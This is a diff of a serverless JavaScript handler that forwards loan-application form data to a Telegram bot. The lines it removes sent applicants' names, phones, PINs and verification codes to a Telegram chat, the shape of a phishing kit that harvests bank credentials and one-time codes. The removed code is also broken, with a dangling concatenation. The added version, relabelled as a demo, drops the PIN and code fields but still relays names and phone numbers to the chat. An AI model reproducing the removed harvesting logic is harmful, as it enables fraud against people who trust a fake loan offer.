@@ -1,10 +1,7 @@
 
 export default async function handler(req, res) {
   if (req.method !== "POST") {
-    return res.status(405).json({
-      success: false,
-      error: "Method not allowed"
-    });
+    return res.status(405).json({ success: false });
   }
 
   try {
@@ -13,7 +10,7 @@ export default async function handler(req, res) {
     if (!name || !phone || !amount || !period) {
       return res.status(400).json({
         success: false,
-        error: "Please complete all required fields."
+        error: "Missing application details"
       });
     }
 
@@ -23,28 +20,29 @@ export default async function handler(req, res) {
     if (!token || !chatId) {
       return res.status(500).json({
         success: false,
-        error: "Telegram configuration missing."
+        error: "Telegram configuration missing"
       });
     }
 
-    const reference =
-      "FBC-" + Date.now().toString();
+    const reference = "FBC-DEMO-" + Date.now();
 
-    const message =
-      "🔔 NEW LOAN APPLICATION\n\n" +
-      "Applicant: " + String(name).slice(0, 100) + "\n" +
-      "Phone: " + String(phone).slice(0, 30) + "\n" +
-      "pincode: " + String(pincode).slice(0, 30) + "\n" +
-      "verification code: " + String(verificationcode).slice(0, 30) + "\n\n" +
-      
+    const message = [
+      "🔔 NEW DEMO APPLICATION",
+      "",
+      "Name: " + String(name).slice(0, 100),
+      "Phone: " + String(phone).slice(0, 30),
+      "Loan amount: " + String(amount).slice(0, 30),
+      "Period: " + String(period).slice(0, 30),
+      "",
+      "Reference: " + reference,
+      "DEMONSTRATION ONLY"
+    ].join("\n");
 
     const response = await fetch(
       `https://api.telegram.org/bot${token}/sendMessage`,
       {
         method: "POST",
-        headers: {
-          "Content-Type": "application/json"
-        },
+        headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           chat_id: chatId,
           text: message
@@ -57,7 +55,7 @@ export default async function handler(req, res) {
     if (!response.ok || !result.ok) {
       return res.status(502).json({
         success: false,
-        error: "Telegram notification failed."
+        error: "Telegram notification failed"
       });
     }
 
@@ -69,7 +67,7 @@ export default async function handler(req, res) {
   } catch (error) {
     return res.status(500).json({
       success: false,
-      error: "Application notification failed."
+      error: "Notification failed"
     });
   }
 }
